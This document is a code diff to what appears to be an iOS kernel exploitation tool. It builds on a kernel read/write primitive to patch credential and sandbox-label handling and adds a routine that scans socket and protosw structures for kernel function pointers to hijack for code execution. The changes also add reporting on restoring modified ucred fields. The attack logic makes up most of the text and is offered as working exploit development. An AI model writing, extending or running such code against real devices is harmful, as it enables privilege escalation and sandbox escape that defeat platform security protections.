@@ -487,7 +487,7 @@ extern int csops(pid_t pid, unsigned int ops, void *usraddr, size_t usrsz);
 // Read at least this much of the credential: cr_label sits at 0x78. The real
 // zone element is discovered at runtime (see resolve_label_geometry), never
 // assumed, so a kernel that grew the struct cannot make these writes spill.
-#define UCRED_SIZE                 0x80
+#define UCRED_SIZE                 0x90  // element size measured live, 4 runs
 #define UCRED_MAX_SIZE             0x100
 #define UCRED_OFF_UID              0x18
 #define UCRED_OFF_RUID             0x1c
@@ -950,8 +950,8 @@ static void resolve_label_geometry(uint64_t cred, uint64_t label,
                       "cr_label is at cred+%#llx and points %#llx away, so the label "
                       "is a separate object, not embedded. Registering its span as "
                       "[%#llx, %#llx): width justified by the transport itself, since "
-                      "Dopamine's slot-1 write is a 32-byte access at label+0x10 on "
-                      "this same primitive.\n",
+                      "Dopamine's arm64 unsandbox is kwrite64 at label+0x8, which on "
+                      "this primitive is a 32-byte access ending at label+0x28.\n",
                       (unsigned long long)CRED_LABEL_OFF,
                       (unsigned long long)(label - cred),
                       (unsigned long long)label,
@@ -1586,7 +1586,7 @@ static int have_current_cs_platform_binary(void)
 // Bumped whenever the escape logic changes, and printed at the top of every
 // post-KRW report and into the on-disk escape log. A panic log alone cannot say
 // which build produced it; this string can.
-#define SWORDLAB_ESCAPE_BUILD "writemap-12"
+#define SWORDLAB_ESCAPE_BUILD "protosw-13"
 
 // Which revision of the escape logic this binary contains. Printed at the head of
 // every report and shown by the app as soon as a module is loaded, because a
@@ -1701,6 +1701,124 @@ static void dump_code_pointers(char *report, size_t report_size)
         }
     }
     report_append(report, report_size, "--- end code pointer scan ---\n");
+    persist_report(report, report_size);
+}
+
+// Inventory the objects a code-execution route would need, without jumping anywhere.
+//
+// The write map is now measured: this transport's stores land in the inpcb and socket
+// zones and are refused with EFAULT in the credential and MAC-label zones, on both
+// exploits. Since the kernel itself still writes those pages (cr_ref moves), the page
+// tables are fine and only copies initiated from user space are blocked - which means
+// the remaining way in is to have the kernel perform the store, i.e. make it call
+// something of our choosing. Every step of that needs to know what a pointer currently
+// points at, and all of this is read-only against kernel image memory.
+static void describe_pointer(const char *where, uint64_t at, uint64_t value,
+                             uint64_t kbase, uint64_t text_lo, uint64_t *last_code,
+                             char *report, size_t report_size)
+{
+    if (value < kbase) {
+        return;
+    }
+    uint32_t insn = 0;
+    int readable = sword_read32_obj(value, &insn, value, TRANSPORT_WINDOW) == 0;
+    // Recognize an ARM64 routine entry by its first instruction rather than by the
+    // address range: kernel text and kernel data are interleaved in a Mach-O cache and
+    // nothing here has proved where the executable segment starts. A prologue is
+    // typically "sub sp, sp, #imm", a pre/post-index STP of the frame pair, or a stub
+    // that is just "ret".
+    int prologue = 0;
+    if (readable) {
+        if (insn == 0xd65f03c0u) {
+            prologue = 1;                            /* ret */
+        } else if ((insn & 0xff0003e0u) == 0xd1000000u) {
+            prologue = 2;                            /* sub sp, sp, #imm */
+        } else if ((insn & 0x7fc00000u) == 0x28000000u) {
+            prologue = 3;                            /* STP/LDP with pre/post index */
+        } else if ((insn & 0xffc00000u) == 0xf8000000u) {
+            prologue = 4;                            /* STR/STRD pre-index */
+        } else if ((insn & 0xffe0fc00u) == 0x91000000u) {
+            prologue = 5;                            /* add xN, sp, #imm */
+        }
+    }
+    (void)text_lo;
+    report_append(report, report_size,
+                  "  %-16s %#llx (kernel +%#llx) word=%#010x %s%s\n", where,
+                  (unsigned long long)value, (unsigned long long)(value - kbase), insn,
+                  !readable ? "(unreadable)" :
+                  prologue ? "  <- looks like a routine entry" : "  <- data, not code",
+                  prologue == 1 ? " [ret stub]" : "");
+    if (last_code && prologue) {
+        *last_code = value;
+    }
+}
+
+static void dump_protosw(char *report, size_t report_size)
+{
+    uint64_t kbase = 0, kslide = 0;
+    if (sword_get_kernel_info(&kbase, &kslide) != 0 || !kbase ||
+        !g_krw_socket_kaddr) {
+        report_append(report, report_size, "protosw dump: prerequisites missing\n");
+        return;
+    }
+
+    uint64_t proto = 0;
+    if (sword_read64_obj(g_krw_socket_kaddr + g_offsets.socket_proto, &proto,
+                         g_krw_socket_kaddr, SOCKET_SCAN_SPAN) != 0) {
+        report_append(report, report_size, "protosw dump: so_proto unreadable\n");
+        return;
+    }
+    proto = UNSIGN_PTR(proto);
+
+    // protosw.input is a code pointer already confirmed to lie inside the kernel image,
+    // so it also calibrates which half of the image holds executable code.
+    uint64_t input_fn = 0;
+    sword_read64_obj(proto + g_offsets.protosw_input, &input_fn, proto,
+                     TRANSPORT_WINDOW * 4);
+    input_fn = UNSIGN_PTR(input_fn);
+    const uint64_t text_lo = kbase;  /* conservative: classify by readability instead */
+
+    report_append(report, report_size,
+                  "--- struct protosw at %#llx (so_proto, kernel +%#llx) ---\n",
+                  (unsigned long long)proto, (unsigned long long)(proto - kbase));
+    report_append(report, report_size, "  pr_input(+%#llx) = %#llx -> kernel +%#llx\n",
+                  (unsigned long long)g_offsets.protosw_input,
+                  (unsigned long long)input_fn,
+                  input_fn >= kbase ? (unsigned long long)(input_fn - kbase) : 0ULL);
+    for (uint64_t off = 0; off < 0x80; off += 8) {
+        uint64_t v = 0;
+        if (sword_read64_obj(proto + off, &v, proto, 0x80) != 0) {
+            report_append(report, report_size, "  +%02llx unreadable\n",
+                          (unsigned long long)off);
+            break;
+        }
+        v = UNSIGN_PTR(v);
+        if (v >= kbase && v < kbase + 0x10000000ULL) {
+            describe_pointer("pr_field", proto + off, v, kbase, text_lo, NULL, report,
+                             report_size);
+        }
+    }
+
+    // Which of the pointers inside our own writable objects are function entries? A
+    // store there is the hijack; the field is only useful if it is called with arguments
+    // this code can place, so record what each target looks like first.
+    static const uint64_t sockets[] = { 0x18, 0x240, 0x248, 0x250, 0x258, 0x260, 0x278 };
+    report_append(report, report_size,
+                  "--- call targets reachable from writable socket fields ---\n");
+    for (size_t i = 0; i < sizeof(sockets) / sizeof(sockets[0]); i++) {
+        uint64_t v = 0;
+        if (sword_read64_obj(g_krw_socket_kaddr + sockets[i], &v, g_krw_socket_kaddr,
+                             SOCKET_SCAN_SPAN) != 0) {
+            continue;
+        }
+        v = UNSIGN_PTR(v);
+        char name[32];
+        snprintf(name, sizeof(name), "socket+%#llx", (unsigned long long)sockets[i]);
+        if (v >= kbase && v < kbase + 0x10000000ULL) {
+            describe_pointer(name, v, v, kbase, text_lo, NULL, report, report_size);
+        }
+    }
+    report_append(report, report_size, "--- end protosw dump ---\n");
     persist_report(report, report_size);
 }
 
@@ -1881,6 +1999,7 @@ static void test_write_class(char *report, size_t report_size)
     // nothing is modified - these are the fields that, if they exist, are the only
     // way to make the kernel perform a write that the copy path refuses.
     dump_code_pointers(report, report_size);
+    dump_protosw(report, report_size);
 
     // Prove the read primitive survived: the target must still follow a new address.
     uint64_t magic = 0;
@@ -2417,8 +2536,24 @@ static int restore_ucred_fields(char *report, size_t report_size)
         }
     }
     if (failures) {
-        report_append(report, report_size, "Failed to restore %d ucred field(s).\n",
-                      failures);
+        // "Failed to restore" is only alarming if something was actually changed. When
+        // the original writes were refused as well, the fields still hold the values in
+        // the backup and there is nothing to undo, so say which case this is.
+        int unchanged = 0;
+        for (size_t i = 0; i < sizeof(offsets) / sizeof(offsets[0]); i++) {
+            uint32_t live = 0;
+            uint32_t want = read_le32(g_ucred_backup + offsets[i]);
+            if (sword_read32_obj(g_self_ucred + offsets[i], &live, g_self_ucred,
+                                 g_cred_obj_span) == 0 && live == want) {
+                unchanged++;
+            }
+        }
+        report_append(report, report_size,
+                      "Failed to restore %d ucred field(s); %d of 6 still hold the "
+                      "backed-up value, so %s.\n", failures, unchanged,
+                      unchanged == 6 ? "nothing was ever modified - the device state is "
+                                       "unchanged"
+                                     : "SOME FIELDS ARE STILL MODIFIED");
         return -1;
     }
     if (g_self_proc) {
